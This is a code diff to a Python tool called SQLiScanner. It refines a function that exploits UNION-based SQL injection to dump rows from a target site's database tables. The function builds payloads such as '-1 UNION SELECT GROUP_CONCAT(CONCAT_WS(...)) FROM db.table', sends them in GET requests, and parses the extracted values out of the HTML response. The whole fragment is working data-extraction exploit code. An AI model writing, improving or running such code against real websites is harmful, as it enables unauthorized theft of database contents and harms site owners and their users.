@@ -507,15 +507,18 @@ class SQLiScanner:
             # Dump first 3 columns for performance
             cols_to_dump = columns[:min(3, len(columns))]
             
+            if not cols_to_dump:
+                return []
+            
             prefixes = ["55", "55'", "-1", "-1'"]
             db_encoded = database.replace("'", "\\'") 
             table_encoded = table.replace("'", "\\'") 
             
             for prefix in prefixes:
                 payload_parts = ['NULL'] * col_count
-                # Use CONCAT_WS to separate columns
-                concat_cols = ','.join([f"IFNULL({col},'NULL')" for col in cols_to_dump])
-                payload_parts[0] = f"CONCAT_WS('|',{concat_cols})"
+                # Use CONCAT_WS with unique separator for each row
+                concat_cols = ','.join([f"IFNULL(CAST({col} AS CHAR),'NULL')" for col in cols_to_dump])
+                payload_parts[0] = f"GROUP_CONCAT(CONCAT_WS('###',{concat_cols}) SEPARATOR '|||')"
                 payload_str = ','.join(payload_parts)
                 
                 payload = f"{prefix} UNION SELECT {payload_str} FROM {db_encoded}.{table_encoded} LIMIT 10"
@@ -523,27 +526,34 @@ class SQLiScanner:
                 response = self.session.get(test_url, timeout=self.timeout)
                 
                 if response.status_code == 200:
-                    text = re.sub(r'<[^>]+>', '\n', response.text)
-                    # Look for pipe-separated data
-                    data_pattern = r'([^\s|]+\|[^\s|]+(?:\|[^\s|]+)?)'
-                    matches = re.findall(data_pattern, text)
-                    
-                    seen = set()
-                    for match in matches:
-                        if match not in seen and '|' in match:
-                            row_data = match.split('|')
-                            if len(row_data) >= 2:
-                                row = {}
-                                for i, col_name in enumerate(cols_to_dump):
-                                    if i < len(row_data):
-                                        row[col_name] = row_data[i]
-                                data.append(row)
-                                seen.add(match)
-                                if len(data) >= 10:
-                                    break
-                    
-                    if data:
-                        break
+                    if '|||' in response.text:
+                        # Split by row separator
+                        rows = response.text.split('|||')
+                        
+                        for row_text in rows:
+                            # Remove HTML tags
+                            clean = re.sub(r'<[^>]+>', '', row_text)
+                            
+                            # Look for our column separator
+                            if '###' in clean:
+                                values = clean.split('###')
+                                if len(values) >= len(cols_to_dump):
+                                    row = {}
+                                    for i, col_name in enumerate(cols_to_dump):
+                                        if i < len(values):
+                                            # Clean value
+                                            val = values[i].strip()
+                                            if val and val != 'NULL' and len(val) > 0:
+                                                row[col_name] = val
+                                    
+                                    if row and len(row) >= 2:  # At least 2 columns with data
+                                        data.append(row)
+                                        if len(data) >= 10:
+                                            break
+                        
+                        if data:
+                            logger.info(f"    [+] Dumped {len(data)} rows from '{database}.{table}'")
+                            break
             
             return data
         except Exception as e:
